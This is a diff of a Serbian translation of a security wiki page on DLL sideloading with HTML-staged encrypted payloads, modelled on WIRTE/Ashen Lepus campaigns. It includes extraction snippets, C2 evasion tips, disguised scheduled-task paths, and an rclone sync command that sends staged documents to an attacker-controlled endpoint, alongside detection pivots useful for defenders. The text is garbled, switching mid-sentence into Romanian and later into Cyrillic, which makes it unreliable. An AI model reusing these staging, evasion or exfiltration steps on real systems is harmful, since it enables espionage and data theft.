@@ -1,24 +1,24 @@
-# Napredno DLL sideloading sa insceniranjem payload-a ugrađenih u HTML
+# <span class="translation-source-anchor" id="advanced-dll-side-loading-with-html-embedded-payload-staging"></span>Napredno bočno učitavanje DLL-a uz isporuku korisnog tereta ugrađenog u HTML
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Pregled tradecraft-a
+## <span class="translation-source-anchor" id="tradecraft-overview"></span>Pregled taktika
 
-Ashen Lepus (poznat i kao WIRTE) prilagodio je ponovljiv obrazac koji povezuje DLL sideloading, inscenirane HTML payload-e i modularna .NET backdoor rešenja radi opstanka unutar diplomatskih mreža Bliskog istoka. Ovu tehniku može ponovo da upotrebi bilo koji operater, jer se oslanja na:<sup>[[1]](#references)</sup>
+Ashen Lepus (poznat i kao WIRTE) je naoružao ponovljiv obrazac koji povezuje bočno učitavanje DLL-a, HTML korisne terete u fazama i modularna .NET zadnja vrata kako bi se održao u diplomatskim mrežama Bliskog istoka. Ovu tehniku može da ponovi bilo koji operater jer se oslanja na:<sup>[[1]](#references)</sup>
 
-- **Društveni inženjering zasnovan na arhivama**: bezazleni PDF-ovi upućuju mete da preuzmu RAR arhivu sa sajta za deljenje datoteka. Arhiva sadrži EXE koji izgleda kao pravi pregledač dokumenata, zlonamerni DLL nazvan po pouzdanoj biblioteci (npr. `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll`) i lažni `Document.pdf`.
-- **Zloupotreba redosleda pretrage DLL-ova**: žrtva dvaput klikne na EXE, Windows učitava DLL import iz trenutnog direktorijuma, a zlonamerni loader (AshenLoader) izvršava se unutar pouzdanog procesa dok se lažni PDF otvara kako bi se izbegla sumnja.
-- **Insceniranje pomoću alata koji su već prisutni na sistemu**: svaka naredna faza (AshenStager → AshenOrchestrator → moduli) ostaje van diska dok ne zatreba, a isporučuje se kao šifrovani blob sakriven u inače bezazlenim HTML odgovorima.
+- **Socijalni inženjering zasnovan na arhivama**: bezazleni PDF-ovi upućuju mete da preuzmu RAR arhivu sa sajta za deljenje datoteka. Arhiva sadrži EXE program za pregled dokumenata koji izgleda kao pravi, zlonamerni DLL nazvan po pouzdanoj biblioteci (npr. `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll`) i mamac `Document.pdf`.
+- **Zloupotreba redosleda pretrage DLL-a**: žrtva dvaput klikne na EXE, Windows učitava DLL iz trenutnog direktorijuma, a zlonamerni učitavač (AshenLoader) izvršava se unutar pouzdanog procesa dok se otvara lažni PDF kako ne bi izazvao sumnju.
+- **Isporuka u fazama korišćenjem legitimnih sistemskih alata**: svaka naredna faza (AshenStager → AshenOrchestrator → moduli) ostaje van diska do trenutka kada zatreba; isporučuje se u obliku šifrovanih blobova skrivenih u inače bezazlenim HTML odgovorima.
 
-## Višefazni lanac sideloading-a
+## <span class="translation-source-anchor" id="multi-stage-side-loading-chain"></span>Lanac višefaznog bočnog učitavanja
 
-1. **Lažni EXE → AshenLoader**: EXE učitava AshenLoader putem sideloading-a; AshenLoader prikuplja podatke o hostu, šifruje ih pomoću AES-CTR-a i šalje ih POST zahtevom u promenljivim parametrima kao što su `token=`, `id=`, `q=` ili `auth=` ka putanjama koje liče na API (npr. `/api/v2/account`).<sup>[[1]](#references)</sup>
-2. **Izdvajanje iz HTML-a**: C2 otkriva narednu fazu samo kada se utvrdi da se IP adresa klijenta geografski nalazi u ciljnom regionu i kada se `User-Agent` podudara sa implantom, čime se ometaju sandbox okruženja. Kada provere prođu, HTTP telo sadrži blob `<headerp>...</headerp>` sa Base64/AES-CTR šifrovanim payload-om AshenStager-a.
-3. **Drugi sideload**: AshenStager se postavlja uz drugi legitimni binarni fajl koji importuje `wtsapi32.dll`. Zlonamerna kopija ubrizgana u binarni fajl preuzima dodatni HTML i ovog puta izdvaja `<article>...</article>` da bi povratila AshenOrchestrator.
-4. **AshenOrchestrator**: modularni .NET kontroler koji dekodira Base64 JSON konfiguraciju. Polja `tg` i `au` iz konfiguracije spajaju se i heširaju da bi se dobio AES ključ, koji dešifruje `xrk`. Dobijeni bajtovi služe kao XOR ključ za svaki naredni preuzeti blob modula.
-5. **Isporuka modula**: svaki modul opisuju HTML komentari koji parser preusmeravaju na proizvoljnu oznaku, zaobilazeći statička pravila koja proveravaju samo `<headerp>` ili `<article>`. Moduli obuhvataju persistence (`PR*`), deinstalacione programe (`UN*`), izviđanje (`SN`), snimanje ekrana (`SCT`) i istraživanje datoteka (`FE`).
+1. **Lažni EXE → AshenLoader**: EXE bočno učitava AshenLoader, koji izviđa sistem, šifruje ga pomoću AES-CTR-a i šalje POST zahtevom unutar rotirajućih parametara kao što su `token=`, `id=`, `q=` ili `auth=` ka putanjama koje liče na API (npr. `/api/v2/account`).<sup>[[1]](#references)</sup>
+2. **Izdvajanje iz HTML-a**: C2 odaje sledeću fazu samo kada geolokacija IP adrese klijenta pokaže da se nalazi u ciljnom regionu i kada se `User-Agent` podudara sa implantom, čime se osujećuju sandbox okruženja. Kada provere prođu, HTTP telo sadrži blob `<headerp>...</headerp>` sa korisnim teretom AshenStager-a, šifrovanim pomoću Base64/AES-CTR-a.
+3. **Drugo bočno učitavanje**: AshenStager se postavlja zajedno sa drugim legitimnim binarnim fajlom koji uvozi `wtsapi32.dll`. Zlonamerna kopija ubačena u binarni fajl preuzima još HTML-a, ovog puta izdvajajući `<article>...</article>` kako bi povratila AshenOrchestrator.
+4. **AshenOrchestrator**: modularni .NET kontroler koji dekodira Base64 JSON konfiguraciju. Polja `tg` i `au` iz konfiguracije spajaju se i heširaju u AES ključ, koji dešifruje `xrk`. Dobijeni bajtovi služe kao XOR ključ za svaki naknadno preuzet blob modula.
+5. **Isporuka modula**: svaki modul je opisan u HTML komentarima koji preusmeravaju parser na proizvoljnu oznaku, zaobilazeći statička pravila koja traže samo `<headerp>` ili `<article>`. Moduli obuhvataju održavanje prisustva (`PR*`), programe za deinstalaciju (`UN*`), izviđanje (`SN`), snimanje ekrana (`SCT`) i pregledanje datoteka (`FE`).
 
-### Obrazac za parsiranje HTML kontejnera
+### <span class="translation-source-anchor" id="html-container-parsing-pattern"></span>Obrazac parsiranja HTML kontejnera
 
 ```csharp
 var tag = Regex.Match(html, "<!--\s*TAG:\s*<(.*?)>\s*-->").Groups[1].Value;
@@ -28,9 +28,9 @@ var module = XorBytes(aesBytes, xorKey);
 LoadModule(JsonDocument.Parse(Encoding.UTF8.GetString(module)));
 ```
 
-Čak i ako branioci blokiraju ili uklone određeni element, operator treba samo da promeni tag naveden u HTML komentaru da bi nastavio isporuku.<sup>[[1]](#references)</sup>
+Čak i ako branioci blokiraju ili uklone određeni element, operater samo treba da promeni oznaku naznačenu u HTML komentaru da bi nastavio isporuku.<sup>[[1]](#references)</sup>
 
-### Brzi pomoćnik za izdvajanje (Python)
+### <span class="translation-source-anchor" id="quick-extraction-helper-python"></span>Pomoćni alat za brzo izdvajanje (Python)
 
 ```python
 import base64, re, requests
@@ -42,18 +42,18 @@ blob = base64.b64decode(b64)
 # decrypt blob with AES-CTR, then XOR if required
 ```
 
-## Paralele sa izbegavanjem detekcije pomoću HTML staginga
+## <span class="translation-source-anchor" id="html-staging-evasion-parallels"></span>Sličnosti sa izbegavanjem detekcije putem HTML isporuke u fazama
 
-Nedavna istraživanja HTML smugglinga (Talos) ističu payload-e skrivene kao Base64 stringovi unutar `<script>` blokova u HTML prilozima, koji se dekodiraju pomoću JavaScripta tokom izvršavanja.<sup>[[2]](#references)</sup> Isti trik može ponovo da se upotrebi za C2 odgovore: postaviti šifrovane blobove unutar script taga (ili drugog DOM elementa) i dekodirati ih u memoriji pre AES/XOR obrade, tako da stranica izgleda kao običan HTML. Talos takođe prikazuje višeslojnu obfuskaciju (preimenovanje identifikatora uz Base64/Caesar/AES) unutar script tagova, što se lako primenjuje na C2 blobove staged u HTML-u.<sup>[[2]](#references)</sup> Kasniji Talos tekst o **hidden text salting** tehnici takođe je relevantan: razdvajanje Base64 sadržaja nebitnim HTML komentarima ili razmacima dovoljno je da zbuni jednostavne regex ekstraktore, dok rekonstrukcija u browseru ostaje trivijalna.<sup>[[7]](#references)</sup>
+Nedavna istraživanja HTML krijumčarenja (Talos) ističu korisne terete skrivene kao Base64 nizovi unutar blokova `<script>` u HTML prilozima, koji se dekodiraju pomoću JavaScript-a tokom izvršavanja.<sup>[[2]](#references)</sup> Isti trik može se ponovo upotrebiti za C2 odgovore: ubaciti šifrovane blobove u oznaku script (ili drugi DOM element) i dekodirati ih u memoriji pre AES/XOR obrade, tako da stranica izgleda kao običan HTML. Talos takođe prikazuje višeslojnu zamagljenost (preimenovanje identifikatora uz Base64/Caesar/AES) unutar oznaka script, što se lako uklapa u C2 blobove isporučene kroz HTML.<sup>[[2]](#references)</sup> Relevantan je i kasniji Talosov tekst o **dodavanju lažnih podataka u skriveni tekst** : razbijanje Base64 niza nebitnim HTML komentarima ili razmacima dovoljno je da osujeti jednostavne regex izdvajivače, dok je njegovo sastavljanje u pregledaču i dalje trivijalno.<sup>[[7]](#references)</sup>
 
-## Napomene o novijim varijantama (2024-2025)
+## <span class="translation-source-anchor" id="recent-variant-notes-2024-2025"></span>Napomene o novijim varijantama (2024–2025)
 
-- Check Point je 2024. zabeležio WIRTE kampanje koje su se i dalje oslanjale na sideloading zasnovan na arhivama, ali su koristile `propsys.dll` (stagerx64) kao prvu fazu. Stager dekodira sledeći payload pomoću Base64 + XOR (ključ `53`), šalje HTTP zahteve sa hardkodiranim `User-Agent` i izdvaja šifrovane blobove ugrađene između HTML tagova. U jednoj laენი, stage-ul a fost reconstruit dintr-o listă lungă de șiruri IP încorporate, decodate prin `RtlIpv4StringToAddressA`, apoi concatenate în octeții payloadului.<sup>[[3]](#references)</sup>
-- OWN-CERT a documentat unelte WIRTE mai vechi în care dropperul side-loaded `wtsapi32.dll` proteja șirurile cu Base64 + TEA și folosea chiar numele DLL-ului ca cheie de decriptare, apoi obfusca datele de identificare a gazdei cu XOR/Base64 înainte de a le trimite către C2.<sup>[[4]](#references)</sup>
+- Check Point je 2024. zabeležio WIRTE kampanje koje su se i dalje oslanjale na bočno učitavanje zasnovano na arhivama, ali su kao prvu fazu koristile `propsys.dll` (stagerx64). Stager dekodira sledeći korisni teret pomoću Base64-a i XOR-a (ključ `53`), šalje HTTP zahteve sa unapred zadatim `User-Agent` nizom i izdvaja šifrovane blobove ugrađene između HTML oznaka. У једној грани, фаза је реконструисана из дугачке листе уграђених IP стрингова декодираних помоћу `RtlIpv4StringToAddressA`, а затим спојених у бајтове корисног терета.<sup>[[3]](#references)</sup>
+- OWN-CERT је раније документовао WIRTE алате у којима је бочни `wtsapi32.dll` дропер штитио стрингове помоћу Base64 + TEA и користио само име DLL-а као кључ за дешифровање, а затим XOR/Base64 обфусковао податке за идентификацију хоста пре слања на C2.<sup>[[4]](#references)</sup>
 
-## Rekonstrukcija IP-kodiranih stage-ova
+## <span class="translation-source-anchor" id="reconstructing-ip-encoded-stages"></span>Реконструкција фаза кодираних у IP адресама
 
-WIRTE-ova grana iz 2024. sa `propsys.dll` pokazuje da sledeći PE ne mora da bude smešten kao jedan neprekinuti HTML blob. Loader može da pohrani bajtove stage-a kao stringove u formatu dotted-quad i ponovo ih sastavi pomoću `RtlIpv4StringToAddressA`, što je obrazac blisko povezan sa Hive-ovim **IPfuscation** tradecraftom.<sup>[[3]](#references)[[5]](#references)</sup> Operativno, ovo je korisno kada akter želi da HTML stranica sadrži ono što izgleda kao bezazleni IOC-ovi ili konfiguracioni podaci, umesto očiglednog Base64 payloada.
+WIRTE-ова грана из 2024. са `propsys.dll` показује да наредни PE не мора да буде смештен у једном непрекинутом HTML блоку. Учитавач може да смести бајтове фазе у облику стрингова са четири октета раздвојена тачкама и поново их састави помоћу `RtlIpv4StringToAddressA`, обрасца блиско повезаног са Hive-овом техником **IPfuscation** .<sup>[[3]](#references)[[5]](#references)</sup> Оперативно, ово је корисно када актер жели да HTML страница садржи оно што изгледа као безопасни IOC-ови или конфигурациони подаци, уместо очигледног Base64 корисног терета.
 
 ```python
 import pathlib, re, socket
@@ -64,67 +64,67 @@ blob = b"".join(socket.inet_aton(ip) for ip in ips)
 pathlib.Path("stage.bin").write_bytes(blob)
 ```
 
-Ako oporavljeni bajtovi počinju sa `MZ`, verovatno ste direktno rekonstruisali sledeći PE. Ako ne, proverite da li postoji početni XOR/Base64 sloj ili mali delimiterski segmenti između adresa.
+Ако реконструисани бајтови почињу са `MZ`, вероватно сте директно реконструисали следећи PE. Ако не, проверите да ли постоји почетни XOR/Base64 слој или мали делови раздвојени граничницима између адреса.
 
-## Zamenljiva imena DLL-ova i rotacija hostova
+## <span class="translation-source-anchor" id="swappable-dll-names--host-rotation"></span>Променљива имена DLL-ова и ротација хостова
 
-Važno svojstvo ovog obrasca je da **backend za HTML/AES/XOR staging može ostati nepromenjen, dok se menja samo par za sideloading**. WIRTE je tokom kampanja rotirao između `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll` i `propsys.dll`, što je korisno jer:<sup>[[1]](#references)[[3]](#references)</sup>
+Велика предност овог обрасца је то што **позадински систем за учитавање HTML/AES/XOR садржаја може да остане исти, док се мења само пар за бочно учитавање**. WIRTE је током кампања ротирао између `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll` и `propsys.dll`, што је корисно зато што:<sup>[[1]](#references)[[3]](#references)</sup>
 
-- `propsys.dll` i `wtsapi32.dll` su uobičajena imena Windows DLL-ova za koja branioci očekuju da postoje u `%System32%` / `%SysWOW64%`.
-- Javni katalozi kao što je **HijackLibs** već mapiraju mnoge binarne fajlove koji će učitavati ta imena DLL-ova iz direktorijuma kopirane aplikacije, pa operatori mogu da zamene hostove bez redizajniranja stagera.
-- Potrebno je prilagoditi samo export površinu za svaki host. HTML parser, AES/XOR rutine i module loader obično se mogu neizmenjeni preneti u forwarding proxy DLL.
+- `propsys.dll` и `wtsapi32.dll` су уобичајена имена Windows DLL-ова за које браниоци очекују да постоје у `%System32%` / `%SysWOW64%`.
+- Јавни каталози као што је **HijackLibs** већ мапирају многе бинарне датотеке које ће учитати те DLL-ове из копираног директоријума апликације, што оператерима пружа алтернативне хостове без редизајнирања учитавача.
+- За сваки хост треба прилагодити само скуп извоза. HTML парсер, AES/XOR рутине и учитавач модула обично се могу непромењени пренети у DLL прокси који прослеђује позиве.
 
-Za rad u ofanzivnoj laboratoriji to znači da problem možete podeliti na **(1) pronalaženje stabilnog, potpisanog hosta koji lokalno razrešava izabrano ime DLL-a** i **(2) ponovnu upotrebu iste logike staged-HTML loader-a iza tog DLL-a**.
+За рад у офанзивној лабораторији, то значи да проблем можете поделити на **(1) проналажење стабилног потписаног хоста који локално разрешава изабрано име DLL-а** и **(2) поновну употребу исте логике учитавача HTML садржаја из фазе у том DLL-у**.
 
-## Ojačavanje kriptografije i C2
+## <span class="translation-source-anchor" id="crypto--c2-hardening"></span>Криптографија и ојачавање C2-а
 
-- **AES-CTR svuda**: aktuelni loader-i sadrže 256-bitne ključeve i nonce-ove (npr. `{9a 20 51 98 ...}`), uz opciono dodavanje XOR sloja pomoću stringova kao što je `msasn1.dll` pre ili posle dešifrovanja.<sup>[[1]](#references)</sup>
-- **Varijacije ključnog materijala**: raniji loader-i koristili su Base64 + TEA za zaštitu ugrađenih stringova, pri čemu je ključ za dešifrovanje izveden iz imena zlonamernog DLL-a (npr. `wtsapi32.dll`).<sup>[[4]](#references)</sup>
-- **Razdvajanje infrastrukture + prikrivanje poddomenima**: staging serveri su razdvojeni po alatima, hostuju se na različitim ASN-ovima, a ponekad se nalaze iza poddomena koji izgledaju legitimno, tako da kompromitovanje jednog stage-a ne otkriva ostale.
-- **Krijumčarenje izviđačkih podataka**: popisani podaci sada obuhvataju i sadržaj direktorijuma Program Files radi pronalaženja vrednih aplikacija i uvek se šifruju pre slanja sa hosta.
-- **Rotacija URI-ja**: query parametri i REST putanje menjaju se između kampanja (`/api/v1/account?token=` → `/api/v2/account?auth=`), čime se poništavaju krhke detekcije.
-- **Zaključavanje User-Agent-a + bezbedna preusmeravanja**: C2 infrastruktura odgovara samo na tačne UA stringove, a u suprotnom preusmerava na bezazlene vesti ili zdravstvene sajtove kako bi se uklopila u uobičajeni saobraćaj.
-- **Ograničena isporuka**: serveri su geografski ograničeni i odgovaraju samo pravim implantima. Neodobreni klijenti dobijaju neupadljiv HTML.
+- **AES-CTR свуда**: актуелни учитавачи уграђују 256-битне кључеве и nonce вредности (нпр. `{9a 20 51 98 ...}`) и по избору додају XOR слој помоћу стрингова попут `msasn1.dll` пре или после дешифровања.<sup>[[1]](#references)</sup>
+- **Варијације кључног материјала**: ранији учитавачи су штитили уграђене стрингове помоћу Base64 + TEA, при чему је кључ за дешифровање изведен из имена злонамерног DLL-а (нпр. `wtsapi32.dll`).<sup>[[4]](#references)</sup>
+- **Раздвајање инфраструктуре и камуфлирање поддомена**: сервери за постављање су раздвојени по алатима, хостовани у различитим ASN-овима и понекад постављени иза поддомена који изгледају легитимно, па компромитовање једне фазе не открива остале.
+- **Кријумчарење извиђачких података**: набројани подаци сада обухватају спискове директоријума Program Files ради откривања вредних апликација и увек се шифрују пре напуштања хоста.
+- **Ротација URI-ја**: параметри упита и REST путање се мењају између кампања (`/api/v1/account?token=` → `/api/v2/account?auth=`), чиме се поништавају крхке детекције.
+- **Фиксирање User-Agent-а и безбедна преусмеравања**: C2 инфраструктура одговара само на тачне UA стрингове, а у супротном преусмерава на безопасне вести или здравствене сајтове како би се уклопила у саобраћај.
+- **Контролисана испорука**: приступ серверима је ограничен по географској локацији и они одговарају само стварним имплантима. Неодобрени клијенти добијају безазлен HTML.
 
-## Postojanost i ciklus izvršavanja
+## <span class="translation-source-anchor" id="persistence--execution-loop"></span>Постојаност и циклус извршавања
 
-AshenStager kreira zakazane zadatke koji se predstavljaju kao Windows poslovi održavanja i izvršavaju preko `svchost.exe`, na primer:<sup>[[1]](#references)</sup>
+AshenStager поставља заказане задатке који се маскирају као послови одржавања Windows-а и извршавају преко `svchost.exe`, на пример:<sup>[[1]](#references)</sup>
 
 - `C:\Windows\System32\Tasks\Windows\WindowsDefenderUpdate\Windows Defender Updater`
 - `C:\Windows\System32\Tasks\Windows\WindowsServicesUpdate\Windows Services Updater`
 - `C:\Windows\System32\Tasks\Automatic Windows Update`
 
-Ovi zadaci ponovo pokreću sideloading lanac pri pokretanju sistema ili u određenim intervalima, čime AshenOrchestrator može da zahteva sveže module bez ponovnog pristupa disku.
+Ovi zadaci ponovo pokreću lanac bočnog učitavanja pri pokretanju sistema ili u intervalima, čime se AshenOrchestrator-u omogućava da zatraži nove module bez ponovnog pristupa disku.
 
-## Korišćenje legitimnih klijenata za sinhronizaciju radi eksfiltracije
+## <span class="translation-source-anchor" id="using-benign-sync-clients-for-exfiltration"></span>Korišćenje legitimnih klijenata za sinhronizaciju za eksfiltraciju
 
-Operatori pomoću namenski napravljenog modula smeštaju diplomatska dokumenta u `C:\Users\Public` (čitljiv za sve korisnike i neupadljiv), a zatim preuzimaju legitimni binarni fajl [Rclone](https://rclone.org/) za sinhronizaciju tog direktorijuma sa skladištem koje kontroliše napadač. Unit42 navodi da je ovo prvi put da je primećeno da ovaj akter koristi Rclone za eksfiltraciju, što se uklapa u širi trend zloupotrebe legitimnih alata za sinhronizaciju radi stapanja sa uobičajenim saobraćajem:<sup>[[1]](#references)</sup>
+Operateri, pomoću namenski napravljenog modula, smeštaju diplomatska dokumenta u `C:\Users\Public` (dostupan svima za čitanje i ne izaziva sumnju), a zatim preuzimaju legitimnu [Rclone](https://rclone.org/) binarnu datoteku da bi sinhronizovali taj direktorijum sa skladištem kojim upravljaju napadači. Unit42 navodi da je ovo prvi put da je primećeno da ovaj akter koristi Rclone za eksfiltraciju, što se uklapa u širi trend zloupotrebe legitimnih alata za sinhronizaciju kako bi se uklopili u uobičajeni mrežni saobraćaj:<sup>[[1]](#references)</sup>
 
-1. **Priprema**: kopirajte/prikupite ciljne fajlove u `C:\Users\Public\{campaign}\`.
-2. **Konfiguracija**: isporučite Rclone konfiguraciju koja upućuje na HTTPS endpoint pod kontrolom napadača (npr. `api.technology-system[.]com`).
-3. **Sinhronizacija**: pokrenite `rclone sync "C:\Users\Public\campaign" remote:ingest --transfers 4 --bwlimit 4M --quiet` kako bi saobraćaj ličio na uobičajene cloud rezervne kopije.
+1. **Priprema**: kopiranje/prikupljanje ciljnih datoteka u `C:\Users\Public\{campaign}\`.
+2. **Konfigurisanje**: isporuka Rclone konfiguracije koja upućuje na HTTPS krajnju tačku pod kontrolom napadača (npr. `api.technology-system[.]com`).
+3. **Sinhronizacija**: pokretanje `rclone sync "C:\Users\Public\campaign" remote:ingest --transfers 4 --bwlimit 4M --quiet` kako bi saobraćaj ličio na uobičajene rezervne kopije u oblaku.
 
-Pošto se Rclone često koristi za legitimne procese pravljenja rezervnih kopija, branioci treba da se usredsrede na neuobičajena izvršavanja (novi binarni fajlovi, sumnjivi udaljeni repozitorijumi ili iznenadna sinhronizacija sadržaja iz `C:\Users\Public`).
+Pošto se Rclone često koristi za legitimne postupke pravljenja rezervnih kopija, branioci moraju da obrate pažnju na neuobičajena pokretanja (nove binarne datoteke, sumnjive udaljene lokacije ili iznenadnu sinhronizaciju sadržaja iz `C:\Users\Public`).
 
-## Tačke za detekciju
+## <span class="translation-source-anchor" id="detection-pivots"></span>Tačke za otkrivanje
 
-- Upozoravajte na **potpisane procese** koji neočekivano učitavaju DLL-ove iz putanja u koje korisnik može da upisuje (Procmon filteri + `Get-ProcessMitigation -Module`), naročito kada se imena DLL-ova podudaraju sa `netutils`, `srvcli`, `dwampi`, `wtsapi32` ili `propsys`.<sup>[[6]](#references)</sup>
-- Pregledajte sumnjive HTTPS odgovore u potrazi za **velikim Base64 blokovima ugrađenim u neuobičajene tagove** ili omeđenim komentarima `<!-- TAG: <xyz> -->`.
-- Prvo normalizujte HTML: **uklonite komentare i spojite višestruke razmake pre izdvajanja Base64 sadržaja**, jer izbegavanje detekcije pomoću skrivanja teksta može da podeli payload preko granica komentara.
-- Proširite HTML pretragu na **Base64 stringove unutar `<script>` blokova** (staging u stilu HTML smuggling-a), koji se dekodiraju pomoću JavaScript-a pre AES/XOR obrade.
-- Tražite ponovljene pozive funkcije **`RtlIpv4StringToAddressA`, a zatim sklapanje bafera**, naročito kada okolni stringovi predstavljaju dugačke liste IPv4 adresa, a ne stvarne mrežne ciljeve.
-- Tražite **zakazane zadatke** koji pokreću `svchost.exe` sa argumentima koji nisu vezani za servise ili upućuju nazad na direktorijume dropper-a.
-- Pratite **C2 preusmeravanja** koja vraćaju payload-e samo za tačne `User-Agent` stringove, a u suprotnom preusmeravaju na legitimne vesti ili zdravstvene domene.
-- Nadgledajte pojavu **Rclone** binarnih fajlova izvan lokacija kojima upravlja IT, nove fajlove `rclone.conf` ili poslove sinhronizacije koji preuzimaju podatke iz staging direktorijuma kao što je `C:\Users\Public`.
+- Uključite upozorenje za **potpisane procese** koji neočekivano učitavaju DLL-ove sa putanja na koje korisnik može da upisuje (filteri Procmon-a + `Get-ProcessMitigation -Module`), naročito kada se nazivi DLL-ova poklapaju sa `netutils`, `srvcli`, `dwampi`, `wtsapi32` ili `propsys`.<sup>[[6]](#references)</sup>
+- Pregledajte sumnjive HTTPS odgovore u potrazi za **velikim Base64 blokovima ugrađenim u neuobičajene oznake** ili zaštićenим коментарима `<!-- TAG: <xyz> -->`.
+- Prvo normalizujte HTML: **uklonite komentare i sažmite višestruke razmake pre izdvajanja Base64 sadržaja**, jer izbegavanje detekcije tehnikom skrivanja teksta i ubacivanja nasumičnih znakova može da podeli sadržaj između komentara.
+- Proširite potragu u HTML-u na **Base64 nizove unutar blokova `<script>`** (priprema nalik HTML smuggling-u) koji se dekodiraju pomoću JavaScript-a pre obrade AES/XOR algoritmom.
+- Tražite ponovljene pozive funkcije **`RtlIpv4StringToAddressA`, praćene sastavljanjem bafera**, naročito kada su okolni nizovi duge liste IPv4 adresa, a ne stvarne mrežne mete.
+- Tražite **zakazane zadatke** koji pokreću `svchost.exe` sa argumentima koji nisu uobičajeni za uslugu ili upućuju nazad na direktorijume droppera.
+- Pratite **C2 preusmeravanja** koja vraćaju sadržaj samo za tačne nizove `User-Agent`, a u suprotnom preusmeravaju na legitimne vesti/zdravstvene domene.
+- Pratite pojavu **Rclone** binarnih datoteka van lokacija kojima upravlja IT, novih datoteka `rclone.conf` ili zadataka sinhronizacije koji preuzimaju sadržaj iz direktorijuma za pripremu, kao što je `C:\Users\Public`.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Ashen Lepus, povezan sa Hamasom, cilja diplomatske subjekte na Bliskom istoku novim paketom malvera AshTag](https://unit42.paloaltonetworks.com/hamas-affiliate-ashen-lepus-uses-new-malware-suite-ashtag/)
-- [2] [Skriveno između tagova: uvidi u tehnike izbegavanja detekcije u HTML smuggling-u](https://blog.talosintelligence.com/hidden-between-the-tags-insights-into-evasion-techniques-in-html-smuggling/)
-- [3] [Pretnjič koji je povezan sa Hamasom, WIRTE, nastavlja operacije na Bliskom istoku i prelazi na ometajuće aktivnosti](https://research.checkpoint.com/2024/hamas-affiliated-threat-actor-expands-to-disruptive-activity/)
-- [4] [WIRTE: U potrazi za izgubljenim vremenom](https://www.own.security/en/ressources/blog/wirte-analyse-campagne-cyber-own-cert)
-- [5] [Hive Ransomware koristi novu IPfuscation tehniku za izbegavanje detekcije](https://www.sentinelone.com/blog/hive-ransomware-deploys-novel-ipfuscation-technique/)
-- [6] [Mogući sideloading sistemskih DLL-ova sa lokacija koje nisu sistemske](https://detection.fyi/sigmahq/sigma/windows/image_load/image_load_side_load_from_non_system_location/)
-- [7] [Začinjavanje pretnji putem e-pošte skrivenim tekstom](https://blog.talosintelligence.com/seasoning-email-threats-with-hidden-text-salting/)
+- [1] [Hamasu povezan Ashen Lepus cilja diplomatske entitete na Bliskom istoku novim paketom zlonamernog softvera AshTag](https://unit42.paloaltonetworks.com/hamas-affiliate-ashen-lepus-uses-new-malware-suite-ashtag/)
+- [2] [Skriveno između oznaka: uvid u tehnike izbegavanja detekcije u HTML smuggling-u](https://blog.talosintelligence.com/hidden-between-the-tags-insights-into-evasion-techniques-in-html-smuggling/)
+- [3] [Pretnju predstavlja akter WIRTE povezan sa Hamasom, koji nastavlja operacije na Bliskom istoku i prelazi na ometajuće aktivnosti](https://research.checkpoint.com/2024/hamas-affiliated-threat-actor-expands-to-disruptive-activity/)
+- [4] [WIRTE: u potrazi za izgubljenim vremenom](https://www.own.security/en/ressources/blog/wirte-analyse-campagne-cyber-own-cert)
+- [5] [Hive ransomware primenjuje novu tehniku IPfuscation radi izbegavanja detekcije](https://www.sentinelone.com/blog/hive-ransomware-deploys-novel-ipfuscation-technique/)
+- [6] [Moguće bočno učitavanje sistemskih DLL-ova sa lokacija koje nisu sistemske](https://detection.fyi/sigmahq/sigma/windows/image_load/image_load_side_load_from_non_system_location/)
+- [7] [Začinjavanje pretnji putem e-pošte skrivanjem teksta i ubacivanjem nasumičnih znakova](https://blog.talosintelligence.com/seasoning-email-threats-with-hidden-text-salting/)
 
 {{#include ../../../banners/hacktricks-training.md}}
